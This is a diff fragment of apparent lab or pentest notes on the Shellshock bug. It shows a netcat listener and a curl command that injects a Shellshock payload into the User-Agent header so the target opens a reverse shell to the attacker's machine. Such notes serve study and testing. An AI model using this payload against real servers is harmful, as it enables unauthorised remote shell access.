@@ -46,4 +46,3 @@ Quick Test with Ping:
 Reverse Shell:
 * Listen on Kali: `nc -lnvp 4444`
 * Use curl to make the vulnerable target connect: `curl -v -A "() { test;}; nc [Kali IP] 4444 -e /bin/bash" [URL]`
-* **SUCCESS** (?)
